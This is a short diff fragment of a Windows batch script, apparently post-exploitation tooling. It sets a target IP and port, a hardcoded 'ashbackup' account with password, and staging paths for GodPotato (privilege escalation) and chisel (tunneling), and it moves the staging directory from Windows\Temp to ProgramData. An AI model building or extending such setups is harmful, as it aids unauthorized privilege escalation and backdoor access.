@@ -10,7 +10,7 @@ set "IP=%~1"
 set "PORT=%~2"
 set "USER=ashbackup"
 set "PASS=P@ssw0rd!2026"
-set "DIR=C:\Windows\Temp"
+set "DIR=C:\ProgramData"
 set "GP=%DIR%\GodPotato-NET4.exe"
 set "CH=%DIR%\chisel.exe"
 
